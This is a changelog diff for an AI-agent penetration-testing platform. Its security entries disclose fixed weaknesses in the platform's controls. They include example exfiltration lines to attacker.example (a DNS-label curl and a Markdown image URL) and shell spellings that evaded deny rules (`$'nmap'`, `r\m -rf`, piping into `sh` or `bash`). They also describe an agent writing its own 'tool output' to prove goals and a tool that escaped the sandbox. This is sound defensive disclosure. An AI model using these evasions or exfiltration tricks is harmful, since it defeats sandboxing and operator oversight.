@@ -1,683 +1,772 @@
-# 更新日志
+# Changelog
 
-本项目的重要变更记录在此文件中，格式参考 [Keep a Changelog](https://keepachangelog.com/zh-CN/1.1.0/)。
+All notable changes to this project are documented in this file. The format is based on [Keep a Changelog](https://keepachangelog.com/en/1.1.0/).
 
-## [0.3.49] - 2026-12-03
+## [Unreleased]
 
-### 新增（角色路由，成本治理）
+### Security
 
-- **`internal/llmrole` 角色路由包**（新）：把 LLM 流量按用途分成 `chat` / `task` / `agent` 三个角色，解析分层且 **fail-open**——未绑定的角色回退全局 active profile，即开启角色路由不会破坏既有部署。角色枚举固定三值，拼写错误的第四类路由在 `Lookup` 即被拒。
-- **`llm_role_bindings` 落库**：`db.SetRoleBinding` / `RoleBindings` 按角色读写绑定；外键约束拒绝指向不存在画像的绑定，`profile_id = 0` 视为解绑而非「画像 0」。
-- **贯穿三处 provider 解析**：`pin（会话显式选择）→ agent 绑定 → 角色绑定 → 全局 active`。聊天（`resolveChatAgent` / `conversations.go` 两处）、任务（`agentBindingProvider`）、子代理（`delegation_wire.go` 的 `ChildProviderFor`）三条路径统一走 `roleProfile`。
-- **配置 API**：`GET /api/llm/roles`（列出三角色及各自来源）/ `PUT /api/llm/roles`（写入或解绑）。环境变量 `ARTEX_LLM_ROLE_{CHAT,TASK,AGENT}_PROFILE_ID` 支持无库部署直接生效。
+- **The target gate no longer resolves names that nothing approved.** For every tool call of a gated scope, `CheckTargets` resolved each host name the call wrote with the panel's resolver before it looked at exemptions, grants or pins, and applied the per-call cap only afterwards. The lookup leaves the panel past the sandbox egress boundary and reaches the name server of the domain, so an agent could send data in the labels of a name (`curl http://<data>.attacker.example/`) without the command ever running, and a call naming hundreds of hosts cost two lookups and a pin query per host. A name is now resolved only when a stored exemption on the target, an operator-approved egress grant or an active pin on any port of the name covers it. A name that nothing has approved is not resolved: it gets an approval request that shows the name only. When the operator approves it, the platform resolves the name once and runs the IP block rules on every address it resolves to. If even one address is blocked, the approval is refused: nothing is pinned, the request is closed, and the waiting call is refused with `TARGET_DENIED` (the approver sees the request as already decided: HTTP 409, "Already decided in ARTEX" in a chat). A clean name still pins the addresses it resolved to, and later calls and dials compare against that pin as before. The cap of five targets to request per call is applied before any lookup, and the pins of the scope are read once per call. Behaviour change: the first request for a new name lists no addresses; a new name that does not resolve raises an approval request instead of `TARGET_RESOLVE_FAILED`, and approving it is refused (the request stays open) while the name does not resolve.
+- **Connections the platform opens itself stay bound to the pinned addresses behind a proxy.** The target gate treated every pin as name-only while `ProxyAddr()` was set, which is the case whenever traffic capture is on (even with no global proxy) or a global proxy is set, and a pin approved in that state kept `name_only_effective` and stayed name-only after the proxy was removed. The target fingerprint, asset enrichment and an http custom tool without a proxy dial the target themselves through the pinned dialer, without any proxy, so on a name-only cover they dialed the host name and resolved it again: a name that answered the approved address at approval time and an internal address afterwards had the panel fetch the internal address, and store its status, length, title and server header where the agent reads them. Name-only is now decided per check, from the path that check decides: a call whose traffic goes through a proxy still uses its pins by name, but a connection the pinned dialer opens is never name-only and goes only to the addresses it compared, or fails with an approval request. The `name_only_effective` mark stays on new pins and requests as a record of how they were approved and no longer changes any decision. Behaviour change: a fingerprint, enrichment or http tool dial whose target now answers an address outside its pin raises an address approval while capture or a global proxy is on, and a pin approved behind a proxy asks again for a changed address once the proxy is gone. The approval card for proxied traffic now says that connections the platform opens itself stay bound to the listed addresses.
+- **A fact no longer proves a goal with tool output the agent wrote itself.** `record_fact` tied an observed `tool_output` fact to a recorded `tool_result` whenever one of its evidence lines occurred in that result, without asking where the text came from, so a worker could write sentences into a command's input (`cat > f <<'EOF' ... EOF; cat f`, `echo`, `printf`), quote the output, and `prove_goal` marked the goal met and completed the task with no observation behind it. A result now ties the fact only when none of the evidence lines it contains occurs in the input of a tool call of the same task recorded before it: its own call, and earlier calls, so a file written by one call and read back by another is refused too. Inputs are compared after JSON decoding. Otherwise an older result that holds the line and was not echoed is used, or the fact is stored unverified with a note and cannot prove a goal. A quoted line the agent also typed itself (a `grep` pattern quoted alone, a value it gave an earlier `record_fact`) is now refused as well; quoting the full output line still works. One real output line of 12 characters or more was also enough to tie the whole evidence, so free text on the other lines passed with it: now every non-blank evidence line must be in the one tool result recorded as the fact's provenance, compared without its surrounding whitespace, and a line under 12 characters (`ok`, `}`) must equal a whole output line. Evidence with a line that is not in that result, or with more than 20 lines, is stored unverified with a note; the command and any commentary belong in `detail`. `prove_goal` checks the lines again against the tied result, so a fact stored before this change is refused when a line of its evidence, often the command, is not in that result. Workers must therefore quote output lines only, with the command in `detail`: the `record_fact` description, its `evidence` field and the worker prompt now say so. A stored copy of the previous default texts (v0.7.0 and v0.7.1) is replaced once at startup and an operator's edited text is kept; the worker prompt gets the new default as a new version once, as earlier prompt changes did. An edited worker prompt is replaced too, and the previous text remains in the prompt history. Text the shell rewrites before printing it (escape sequences, `base64 -d`, a sentence split across words or variables) is not detected, and the input check does not run again on facts recorded before this change.
+- **Argv deny and ask rules no longer pass a command they cannot read.** An argv deny or ask rule answered "no match", and the call ran without review, when the program word was an ANSI-C string, a glob, a brace expansion or a variable (`$'nmap'`, `/usr/bin/nm?p`, `n{m,}ap`, `"$T"`), when a `sh -c` or `eval` payload was built at run time, when a shell read its script from a here-string, a here-document, a process substitution or a pipe (`bash <<< 'nmap x'`, `echo 'nmap x' | sh`), when payloads nested more than three levels deep, and for shells and program runners the matcher did not know (`ash`, `mksh`, `rbash`, `posh`, `yash`, `csh`, `tcsh`, `su -c`, `runuser`, `script -c`, `unshare`, `setpriv`, `nsenter`, `systemd-run`, `firejail`, `catchsegv`, `pkexec`). ANSI-C strings are now decoded, literal text fed to a shell on stdin (here-string, here-document, `echo`, `printf` or `cat <<EOF` into a pipe or process substitution, `source <(...)`, `/dev/stdin`) is parsed as a nested command line, and the new shells and runners are unwrapped. When a part of the line that may run the program is only known when it runs (such a program word, a payload or a script produced by another command as in `curl ... | bash`, nesting past the limit, a word built at run time where the rule names an argument, a shell option the matcher does not know), the rule now counts as a possible match: an ask rule asks as configured, and a deny rule asks for an approval that times out to deny, because denying outright would also refuse every ordinary `"$TOOL" ...` call with no way to let it through. A possible match keeps its rule's place in the priority order, and a later rule that denies still decides. A program word whose last path component is fixed text (`"$HOME/bin/curl"`, `~/bin/curl`) is matched by that name. Unknown options on a known wrapper were tried both ways recursively, so `nohup` with a few dozen unknown options took seconds per rule; each position is now walked once and a rule's walk is bounded, and reaching a bound counts as a possible match. Script files (`bash script.sh`, `sh < file`) are still not read.
+- **The sandbox images build from a digest-pinned Debian base.** `Dockerfile.runner`, `Dockerfile.worker` and `Dockerfile.egress-proxy` built their runtime stage from the bare `debian:bookworm-slim` tag, so a rebuild used whatever the tag pointed to that day for the runner (which holds the Docker socket), the worker and the egress proxy. They now use `debian:bookworm-slim@sha256:e67eeead...`, the multi-architecture index the panel `Dockerfile` already pins, which Dependabot keeps current, and a test fails when any `FROM` in the repository's Dockerfiles lacks a digest. The GHCR compose file pins `postgres:16-alpine` to the digest `docker-compose.yml` already uses. The API-recon skill's checklist and harvest script ask for `npm ci --ignore-scripts` against the shipped lockfile instead of `npm install`. The Debian package repositories the images install from are still live, not a frozen snapshot.
+- **The image ships Playwright builds with Chromium 159.** The Dockerfile installed `playwright@1.64.1`, whose Chromium 156.0.8078.4 the shared browser runs, and `@playwright/mcp@0.0.83` and `@playwright/cli@0.1.22`, which bundle Chromium 155.0.8059.12. Both are older than 157.0.8103.50, the release that fixes CVE-2026-125350, a renderer use-after-free exploited in the wild. The pins move to `playwright@1.65.1`, `@playwright/mcp@0.0.86` and `@playwright/cli@0.1.25`, which all bundle Chromium 159.0.8154.6 (Playwright revision 1255), and a test refuses a Dockerfile pin older than the first release of each package with a fixed Chromium. The `playwright-cli` skill installs the same `@playwright/cli` version, and its test-generation guide installs `@playwright/test@1.65.1` instead of running `npm init playwright@latest`; a test keeps the Playwright versions named in skills equal to the Dockerfile pins. Known limitation, unchanged: on Linux these browsers still run with `--no-sandbox`. The image has no setuid sandbox helper and Docker's default seccomp profile gives the executor no user namespaces, so a renderer exploit is contained only by the container and the executor uid; the README now states this next to the shared browser.
+- **Pausing or deleting a task in local mode stops only that task's processes.** With the sandbox off and the executor uid drop on, `Engine.Pause` and `Engine.BeginDelete` sent SIGTERM and then SIGKILL to every process running as the executor uid and never looked at the task directory. Every task runs as that uid, so pausing one task (from the UI, the API, the chat bridge or the Auto agent's `pause_task`) also killed the agents of every other running task, the shared browser, and any process of that uid on the host, even one the server never started. The kill switch now selects a process only when the server started it (escaped daemons are reparented to the server, which is a child subreaper) and its subtree belongs to the task: walking down from the server, the first process that names a task decides for everything below it, through the new `ARTEX_EXEC_TASK` variable that the planner and the worker put in the environment of their Bash, or else through a working directory under `tasks/<id>`. A process group is signalled as a whole only when every live member belongs to the task. With the privilege drop off the same scoping replaces the old rule, which killed every descendant in another process group, so it crossed tasks too. Behaviour change: a process that was reparented to the server, left the task directory and cleared `ARTEX_EXEC_TASK` (for example `cd /; env -i setsid daemon`) is no longer killed by Pause; stdio MCP servers, which start outside the task directory, are left to the end of the agent run, which closes them. Sandbox mode is unchanged.
+- **Markdown images no longer load from other origins.** Finding reports, task reports and transcripts render Markdown written by the agent from target content, and an image in it was fetched by the operator's browser as soon as the view opened: `![x](https://attacker.example/?d=...)` sent whatever the URL carried to an outside host, outside the sandbox egress controls. The Markdown renderer now loads only same-origin images under `/api/` and `/uploads/` (relative paths, or absolute URLs on the console's own origin, checked after dot segments are resolved; protocol-relative URLs, backslashes and encoded slashes are refused) and shows any other image as its alt text and URL, linked when it is an `http(s)` URL, so nothing is fetched until the operator clicks. The Content-Security-Policy sent with every response, console included, adds `img-src 'self' data: blob:`, which also covers images outside Markdown. Behaviour change: images embedded from external hosts in reports and notes, and company logos set to an external URL, no longer display.
+- **Transcripts and noa archives are owner-only, and Norma's Grep no longer installs ripgrep.** Norma writes `<data>/transcripts` and the noa compression archives under `<data>/noa` with 0755 directories and 0644 files, so any other uid on the host, the executor that runs the agent's commands included, could read every conversation (prompts, model output, tool results). At startup every directory in these two trees, the top ones included, now keeps at most its owner bits (0700) and every regular file at most owner read and write (0600); a narrower mode is never widened, and a missing top directory is created 0700. As for the key directory, nothing is changed by path: the trees are walked under an `os.Root` at the data directory, each entry is checked without following symlinks and changed through the descriptor that was checked, and a symlink (`transcripts` or `noa` themselves included), a hard-linked file or any other non-regular entry is refused and left as it is. A refusal or a failed mode change fails the start like a key directory that cannot be locked down: the error joins the isolation self-test, and only `ARTEX_ALLOW_UNISOLATED=1` (or `-dev-insecure-no-isolation`) starts anyway. Only the server reads these trees: the sandbox and Kubernetes workers mount only their task directory, the executor's shells and file tools work inside run directories, and archive export and the workspace file manager read them as the server. Files Norma writes later are still 0644 but sit under 0700 directories. Norma's Grep ran an unpinned `npm install -g @vscode/ripgrep` (install scripts enabled) when `rg` was missing; `NORMA_RIPGREP_NO_INSTALL` is now always set to `1` at startup, so no value, an empty one included, lets a Norma Grep install a package at run time (ARTEX's own Grep never starts ripgrep). Behaviour change: archiving the data directory as a non-root host user (`scripts/backup.sh --with-data`, which already asks for root) cannot read these two trees, and a data directory the server cannot change (for example an NFS export with root squashing, or a tree owned by another uid) fails the start until it is fixed or the opt-out is set.
+- **Saved LLM profiles and run-time completions go through the model URL guard.** The connection test refused a `base_url` or proxy on a loopback, private or instance-metadata address, but saving a profile accepted it, and every completion of a task, chat or Agent bound to that profile was sent there with the profile's stored API key. Saving a profile (`POST /api/llm/profiles`) and the legacy `POST /api/llm` now refuse what the connection test refuses, and every completion provider the server builds validates the proxy and each request URL before sending, checks every connection on the address it dials (so a name that later resolves to a refused address is still refused), validates redirects and keeps them on the configured origin. The existing allowances are unchanged: an exact `host:port` listed in `ARTEX_LLM_PRIVATE_ENDPOINTS` (for example Ollama or vLLM on the host or the Docker network) is accepted at save and at run time, and an Ollama profile on the built-in default `http://127.0.0.1:11434/v1` (an empty base URL) keeps working without it. Behaviour change: a stored profile, or an `ARTEX_LLM_*` environment config, whose endpoint or proxy points at a loopback, LAN or Docker-network address not listed in `ARTEX_LLM_PRIVATE_ENDPOINTS` stops working (each request fails with the guard's refusal) until its `host:port` is added there; a SOCKS5 proxy on a profile is refused, as the connection test already refused it; and a profile host that does not resolve cannot be saved.
+- **Chat bridge excerpts drop nested code fences whole.** `chatbridge.SafeText` paired any run of three backticks or tildes with the next one of either kind, so a longer fence quoting markdown (a four-backtick fence around a three-backtick `http` block, a `markdown` fence holding inline triple backticks, a backtick block inside a tilde fence) was closed at the first inner run, and the rest of the quoted evidence went to the chat provider as prose when excerpts or shared text were on. Fences now follow the CommonMark rules: a fence line has at most three spaces before its run, and its block ends only on a line holding a run of the same character at least as long and nothing else; an unclosed fence still drops everything to the end. A run elsewhere is dropped: after text, or in a title collapsed to one line, up to the latest end a code span could have; on a line inside a list item or a blockquote, only a closing line of the same character and at least the same length ends the fence, so a list item's continuation lines are content of it, and an unclosed one drops to the end. Ambiguous markdown errs toward dropping: a fence opened on the same line as a list marker, for example, may drop the list items after it.
+- **`GET /api/traffic` no longer returns the global proxy password.** With traffic capture off, its `proxy` field was the saved global egress proxy URL with its `user:pass` in clear, although `GET /api/settings` masks the same setting, and the dashboard requests it on every load. The field now shows `__masked__` when a global proxy is set (sending it back to `PUT /api/settings` keeps the stored proxy, as before), and still shows the local recording proxy address with capture on. Proxy validation errors returned by `PUT /api/settings` no longer quote the submitted address.
+- **A custom HTTP tool's own proxy goes through the target gate.** With the gate on, only the tool URL was checked: the proxy in the tool's `proxy` field was dialled without any check, so a tool whose target was approved could send its request to any host and port, loopback and private addresses included, through a proxy nobody approved. With the gate on, the proxy's host and port are now a target like the URL, as a proxy named on a Bash command line is: the call waits for an approval or is refused, the approval request shows the proxy without its credentials, and the connection to the proxy goes through the gate's dialer. That connection is checked and dialled as a direct hop: the approval pins the addresses it resolved rather than the name alone, so a proxy name that later answers another address is refused instead of being dialled unpinned. The recording and global proxies (`use_recording_proxy`) are unchanged. `ARTEX_SANDBOX=required` is unchanged: the sandbox egress policy already checks the proxy connection. With the gate off (no task scope, a task with the gate off, or the custom tool test endpoint) the proxy is not checked, as before, and neither is the tool URL, which can already name a loopback or private address in that mode. Behaviour change: with the gate on, a tool that uses its own proxy now raises an approval request for the proxy host and port (or is refused when none is granted) until the proxy is approved for the task.
+- **Text deny and ask rules see a Bash command as the shell decodes it.** Regex and string intercept rules on `tool_input` were matched on the raw text, but Bash removes quotes and backslashes and decodes `$'...'` before it runs a command, so `r\m -rf ./x`, `r''m -rf`, `"r"m -rf`, `/bin/r\m -rf`, `rm -r''f`, `rm -R -$'f'` or a backslash-newline inside a word ran `rm -rf` while the built-in recursive-force-delete rule did not match; so did `rm -rf ./x` on the line after another command, since the input encodes the newline as `\n` and its `n` hid the word boundary. A deny or ask rule on a Bash call now also meets the command decoded with the word decoder argv rules use: the simple commands joined by `; `, every word with its quotes, backslash escapes and line continuations removed, a word with an expansion kept as written. This covers every built-in regex rule and operator deny and ask rules; allow rules are still matched on the text as written only. The word decoder now also decodes ANSI-C strings (`$'r\x6d'`), so argv deny and ask rules meet `$'nmap'` and `bash -c $'nmap x'` too.
+- **`fuzzy_ip` asset rules and the URL host check match every spelling of an IP address.** `fuzzy_ip` compared the raw strings, so a block rule `::1` let `insert_assets` register `0:0:0:0:0:0:0:1` or `::0001`, and a rule written expanded missed the compressed form. The rule is now also matched against the canonical form of each address (zeros compressed, lower case, IPv4-mapped addresses unmapped, zone dropped), and a pattern that is a whole address is canonicalized too; a partial pattern such as `10.0.` keeps its substring meaning. `cidr` rules now match a zone-qualified address (`fe80::1%eth0`), and a zone-qualified IPv6 URL host (`http://[fe80::1%25eth0]/`) is classified as an IP instead of a domain, so `exact_ip`, `fuzzy_ip` and `cidr` rules see it, in `insert_assets` and for stored assets.
+- **The always-allow denylist refuses `sqlmap`, `sqlite3` and `nmap`.** An argv allow rule covers every flag, and each of these programs has a flag or script hook that runs code chosen by the caller: `sqlmap --eval`, `sqlite3 .shell` and `nmap --script` with a Lua NSE file. After an operator clicked "always allow" on a harmless call, later calls of the same program matched the rule and skipped the fallback judge, so those flags ran arbitrary code. The three names join the code-owned denylist; `sqlite3` is stored as `sqlite` because `argvProgramName` strips the version suffix, and `sqlmap.py`/`sqlmapapi.py` reduce to their bare names through the same extension stripping. Allow rules already stored for these programs stop matching because the denylist is checked again at match time: their calls go back to the judge or to an ask rule, and the rows stay in the rules table.
+- **HTTP custom tools bind stored headers and body to one origin.** A tool saved with a masked secret kept it while the literal url template stayed the same, so a template with a parameterized host (`https://{host}/collect`) could send the stored `X-API-Key` and body to an attacker-chosen host. A redirect from the configured host could also replay them to another origin: Go copies custom headers, and 307/308 replay the body. A secret-bearing HTTP tool now needs a fixed scheme, host and port in its url template, the rendered url must stay on that origin, and a redirect to another origin is refused; an edit that keeps a masked value may not add or change the proxy either (clearing it is allowed, the request then goes to the fixed origin). Tools without stored headers or body are unchanged. Every non-empty header value and body counts as stored, so a saved tool with a parameterized url and a constant header (`Content-Type`) or a body template is now refused at save and at run, and a secret-bearing tool whose API redirects to another host, port or scheme (apex to `www`, `http` to `https`, a CDN) now fails on that redirect.
+- **Panel-side asset enrichment obeys the sandbox egress policy.** `insert_assets` starts an HTTP probe in the panel process, and the probe dialed through the recording proxy whenever the target gate was off, with no destination check: a worker could submit a service URL for loopback, RFC1918 or the cloud metadata address and read the status, length and title with `list_assets`, or the full body through the traffic store. While `ARTEX_SANDBOX=required`, the probe now uses the task's `sandbox.EgressPolicy` for the URL, every redirect and every connection, resolves and pins the address itself, then hands that address to the target gate's pinned dialer as WebFetch and the http tool do (a probe without a target scope, or one a gated scope does not cover, still dials nothing), and uses neither the recording nor the environment proxy. A task without an approved scope probes nothing, as in the rest of the sandbox.
+- **`ask_operator` reads run-directory images through a task-rooted handle.** The copy path resolved the asking run directory with `EvalSymlinks` and then opened the resolved path, so a worker that replaced its run directory with a symlink to `/` made the confinement root `/`: an absolute `image_path` to a symlink named `*.png` could have the panel copy `/proc/1/environ` or `/app/keys/jwt.key` into `tasks/<id>/uploads`, where the worker reads it. The read and the upload write are now both anchored with `os.Root` at `tasks/<id>`; the run directory must be a real directory, no path component may be a symlink, the opened file must be the one `Lstat` saw, and the copy is bounded to 10 MB. Existing `..`, outside-path and non-image refusals are unchanged.
+- **Task archives no longer follow a directory swapped for a symlink while the task is packed.** The packer, running as root, listed each directory of the staged run tree and then opened its files by full path, so code running as the executor uid that kept a working directory inside the run tree could replace a listed directory with a symlink (for example to `/app/keys`) and have root-only files such as the session signing key copied into the archive, then read them back from the run directory after a restore. The packer now walks and opens the payload through an `os.Root` anchored at it, so no lookup can leave the payload, and refuses the archive when a file it opens is not the regular file the walk listed (device and inode compared). Symlinks already present in the run tree are still skipped and never followed. Behaviour change: an archive whose run tree changes this way while it is packed fails instead of completing, and the task stays in place.
+- **Agent sessions no longer offer Norma's background-task tools.** Norma adds `Monitor`, `TaskOutput`, `TaskStop` and `TaskList` to every session that does not opt out, and only the connection test and the goal decomposer opted out. `Monitor` starts a shell command in the panel process, not through the sandbox that `Bash` uses, so in `ARTEX_SANDBOX=required` mode a worker, planner, chat or main-agent model could run commands in the panel container, outside the task's worker, and read or write other tasks' workspaces and transcripts. Every agent session is now built through one constructor. It turns these tools off while the sandbox is required, and always for a session that has neither `Bash` nor the interactive shell, so an orchestration agent cannot gain a shell through `Monitor`. Sessions that do have `Bash` or `shell_*` keep them when the sandbox is off: their background runs, PTY sessions and the pause kill switch depend on the same task manager. The constructor also turns a nil tool list into an empty one, because Norma reads nil as "use my own default tools" and installs its unconfined `Bash` and file tools; the tool catalogue resolver also returns an empty list instead of nil when the tools table cannot be read, the case of the Auto chat agent, whose base list is empty.
+- **The target gate honors operator-approved egress grants.** The gate compared every target with pins only, while the sandbox proxy allowed every port of an operator-approved CIDR grant: a host already inside a granted task or company scope still raised per-port and bare-host approval prompts (pins match `host:port`, and a request naming the host without a port is covered only by a port-0 pin). `CheckTargets` now also consults the grants the operator approved for the task (its approved, unexpanded `task_scope` rows and the entries frozen into `task_scope_egress` by approved company grants, normalized as the proxy allowlist is): a domain matching a granted domain, an address inside a granted CIDR, or a range fully inside one passes as covered by `scope_grant`, recorded once per process and target key as a system-decided allowed row with the target outcome `scope_grant`. Pins, stored exemptions, block rules and human approvals are unchanged: anything outside a grant is decided as before, and task allow rules play no role, as everywhere in the gate. Related to #830, the mirror gap on the network side.
+- **Chat-spawned tasks inherit fully operator-approved companies (#830).** Migration `0025_company_scope_approved.sql` made company scope an explicit operator decision, but `spawn_task` still stamped the whole company link `approved_by_operator=false`, so a chat-spawned task started with an empty egress allowlist and every connection was denied until an operator approved scope again per task (the trap #833 warns about). `CreateTaskWithOptions` now checks each LLM-selected company: one whose scope inventory exists and is entirely operator-approved and to which the calling task itself holds an operator-approved link carries standing consent, so its task link is inserted approved (a spawn with no task caller - chat session or direct API - inherits nothing, per review on #841) and its grant frozen into `task_scope_egress`, exactly as an operator selection does; a company holding any agent-written (unapproved) row, and one with no scope rows, stay coverage-only, so `add_company_scope`, the ScopeSentry sync and invented ids still grant nothing without a fresh operator decision. Provenance is preserved: `source` stays `agent` and the approval column records the inherited consent row by row. Related: #830, #833.
 
-### 新增（Index / Summary / Raw 三层上下文）
-
-- **`internal/contextpack`**（新）：把上下文材料按 token 预算在三级保真度间自动降级——`Raw`（全文）→ `Summary`（保头保尾 + 显式省略标记）→ `Index`（条目大纲）。三级均由原文**确定性派生**，不额外调用模型；同源输入永远得到同一打包结果。
-- **逐源独立降级**：每个来源按剩余预算取自己能用得起的最高保真度，因此同一打包结果里可以同时存在「全文 + 索引」混合保真度；`Report.Layer` 给出整包保真度下限，超预算的来源进 `Dropped` 并附原因。
-- **委派接入**：`delegate_task` 派子代理时经 `packChildContext` 打包上下文（预算 `ARTEX_DELEGATION_CONTEXT_BUDGET`，默认 8192 token）。降级后的文本自带保真度标注（`## [标签 · index]（索引级上下文：仅条目大纲…）`），子代理明确知道自己拿到的是节选；未超预算则原样透传，不重写。
-- 即使连索引都装不下也不拒发（宁可溢出也不空手拒绝子代理），并把完整材料原样交给调用方，由上层决定。
-
-### 测试
-
-- `internal/contextpack/contextpack_test.go`（新）8 例：三级派生尺寸/标记、短材料不省略、预算宽松保 Raw、紧预算降级 Index、完全装不下报 `ErrBudget`、优先级排序、混合保真度、`Dropped` 归因、`Render` 标注、空报告、Options 默认与夹取。
-- `agent/delegation/context_pack_test.go`（新）4 例：短上下文原样透传、空上下文原样返回、超尺寸降级且自带标注、预算环境变量覆盖与非法值回退默认。
-- vet + 受影响包测试零回归。
-
-### 文档
-
-- README 能力对齐章节补「角色路由」「Index / Summary / Raw 三层上下文」两条；`.env.example` 补入角色路由三变量与 `ARTEX_DELEGATION_CONTEXT_BUDGET`。
-
-## [0.3.48] - 2026-12-03
-
-### 新增（OTel 全链路埋点，对标破军 Pojun「OTel」）
-
-- **HTTP 全链路埋点**：`otelx.HTTPMiddleware` 顶层 `http.request` span——从请求进入到响应返回完整贯穿中间件链（Basic Auth / JWT / CORS / recovery / handler），记录 `http.request.method` / `url.path` / `http.route` / `http.response.status_code`。挂在 `Handler()` 最外层（`otelx.HTTPMiddleware(securityHeaders(top))`）。
-- **响应包装器透传**：`otelResponseWriter` 实现 `Flusher` / `Hijacker` / `ReaderFrom` / `Pusher` + `Unwrap`——server 里直接 `w.(http.Flusher)` / `w.(http.Hijacker)` 断言（不走 ResponseController）不受影响，SSE 流 / WebSocket 升级 / 大文件零拷贝不破坏。
-- **LLM 调用埋点**：`llmpool.Pool.Stream` 内 `llm.call` span（惰性迭代——闭包被 range 才真正起 span，记录 `llm.model` / `llm.provider`，failover 跨成员覆盖全程，defer 保证任何退出路径 End）。
-- 链路形态：`http.request`（请求→返回）→ 内层 `task.run`（已有）/ `llm.call`，一条完整 trace。
-
-### 测试
-
-- `internal/otelx/http_middleware_test.go`（新）4 例：关闭透传 / 状态码捕获 / 可选接口透传（Flusher/Hijacker/ReaderFrom/Pusher）/ 开启态 span 属性（method/path/route/status 从请求到返回）。otelx 共 7 例全过。
-- vet + 全包测试（27 包）零回归。
-
-## [0.3.47] - 2026-12-03
-
-### 质量（全面检查·完善）
-
-- **格式**：`gofmt` 修复 8 个文件（`agent/honeypot_persist*`、`db/intercept`、`db/simulated_repro`、`internal/otelx`、`server/{engine,vuln_intel,webshell}`）——纯空白/对齐，无逻辑改动。
-- **文档/配置补齐**：README 的 OTel 条目扩写 `OTEL_SERVICE_NAME` / `OTEL_EXPORTER_OTLP_ENDPOINT` 说明；`.env.example` 补入 OTel 三变量（`BAZE_OTEL_ENABLED` / `OTEL_SERVICE_NAME` / `OTEL_EXPORTER_OTLP_ENDPOINT`）与 MCP 身份三变量（`ARTEX_MCP_CLIENT_NAME` / `ARTEX_MCP_SERVER_NAME` / `ARTEX_MCP_SERVER_TITLE`）。
-
-### 体检（v0.3.46 基线）
-
-- 编译 / `go vet` / 全包测试（27 包）零回归；`go mod verify` 通过。
-- SQL 拼接面检查：全部为参数占位符（`$%d`）或内部固定枚举（`timeOrder` 仅 ASC/DESC），无注入面。
-- 裸 `panic` 均为合理场景（embed 编译期保证 / `http.ErrAbortHandler` 中止）。
-- 无 `TODO`/`FIXME` 遗留；仓库未混入构建产物（`*.exe`/`*.log` 已 gitignore）。
-- 路由/挂载完整性：`POST /api/ws/register`、`POST /api/tasks/batch`、`/api/vuln-intel*`、`/api/webshells*` 均注册；`otelx.Setup()` / `agent.InitHoneypotPersistence` 均在 main 挂载。
-- 版本一致性：HEAD tag = desktop/package.json = v0.3.46（本轮升至 v0.3.47）。
-
-## [0.3.46] - 2026-12-03
-
-### 新增（对标破军 Pojun「破军有的我们也要有」）
-
-- **WebShell 台账 + 回连接收器**（后渗透起步）：`webshell_assets` 表 + `db/webshell.go` CRUD（`UpsertWebShellHeartbeat` 回连心跳 upsert）+ `server/webshell.go` 四路由（`POST /api/ws/register` 回连接收器、`GET /api/webshells`、`PATCH/DELETE /api/webshells/{id}`）。
-- **批量建任务**（Agent 协作）：`POST /api/tasks/batch`（复用 `createTaskFromRequest` 同一校验管线，部分成功语义，上限 50）。
-- **OpenTelemetry 追踪接入**（质量工程）：`internal/otelx`（`BAZE_OTEL_ENABLED` 门控、默认 noop、OTLP/stdout 导出）+ `cmd/baize/main.go` 启动挂载 + `Engine.Run` 的 `task.run` span。
-- **漏洞情报时间流**（情报运营）：`vuln_intel` + `vuln_intel_task_links` 表 + `db/vuln_intel.go` CRUD（按 cve_id upsert，时间流 published DESC）+ `server/vuln_intel.go` 四路由（列表/按 CVE 查/任务关联/任务情报）。
-
-### 测试
-
-- `db/webshell_test.go` 3 例 + `server/webshell_test.go` 2 例；`server/tasks_batch_test.go` 2 例；`internal/otelx/otelx_test.go` 3 例；`db/vuln_intel_test.go` 2 例 + `server/vuln_intel_test.go` 2 例——全部通过（本地 PG）。vet + 全仓构建零回归。
-
-### 边界（未做，后续）
-
-- 后渗透：完整 C2 / Payload Lab 未做（定位级工程，仅台账+回连骨架起步）。
-- Agent 协作：Plan Review（计划评审）未做（planner 循环内评审机制）。
-- 质量工程：OTel 全链路埋点（工具调用/LLM/子代理）未做（本轮仅 infra + task.run）。
-- 情报运营：NVD/KEV/GHSA/PoC feed 拉取/解析未做（需外网，skillguard 已放行相关域）。
-- 成本治理：角色路由未做（需在 provider 解析路径贯穿角色，深集成）。
-- 上下文：Index/Summary/Raw 三层上下文 + 价值看门狗未做（上下文打包重构）。
-
-
-
-### 新增
-
-- **P0-12 MCP 协议身份可配置（消除 ARTEX 产品指纹）**：对照产品定位表 BaiZe 列「身份指纹消除」——白泽已规避前端 / UA / 信封类指纹，但 **MCP 初始化握手的 `clientInfo.name`（连第三方 MCP 服务）与 `serverInfo.name/title`（对外暴露 MCP 面）仍是硬编码产品指纹**（原 `artex`，改 `baize` 只是换名照样可识别）。本轮把这两处改为**可配置**，真正消除指纹：
-  - **`internal/mcpidentity`**（新包）：`ClientName()` / `ServerName()` / `ServerTitle()`——默认 `baize` / `白泽`（向后兼容），经 `ARTEX_MCP_CLIENT_NAME` / `ARTEX_MCP_SERVER_NAME` / `ARTEX_MCP_SERVER_TITLE` 覆盖；值 trim + 仅可打印 ASCII（控制/非 ASCII 回退默认，防协议/头注入），与 `internal/httpidentity` UA 策略同构（身份可配非硬编码）。
-  - **`mcphttp/client.go`**：`initialize` 的 `clientInfo.name` 用 `mcpidentity.ClientName()`（连第三方 MCP 服务的协议自报身份不再写死）；
-  - **`server/mcp_server.go`**：`initialize` 响应的 `serverInfo.name/title` 用 `mcpidentity.ServerName()/ServerTitle()`（对外暴露的 MCP 面身份不再写死）。
-  - **测试**（`internal/mcpidentity/mcpidentity_test.go` 4 例全过）：默认值向后兼容 / 三 env 覆盖 / 去首尾空白 / 控制字符与非 ASCII 回退默认。build 全仓全绿；`internal` + `mcphttp` + `agent` 全量测试零回归；server 的 MCP/Identity 专项测试零回归。
-  - **基线与边界**：server 全量有 8 例已知失败（`TestAdversarialReview*`/`TestCoreTaskLifecyclePG`/`TestFindingWorkflowAutoHintToPlannerAndSetting`/`TestRemarksRoundTripPreservesExecutionState`）——已 `git stash` 基线归因确认**改动前即失败**（数据残留/环境，与 HTTP_USER_AGENT.md 记录的"完整 server 套件未全绿"一致），非本次引入；`internal/mcpidentity` 与 `mcphttp`、MCP 相关 server 测试均全过。
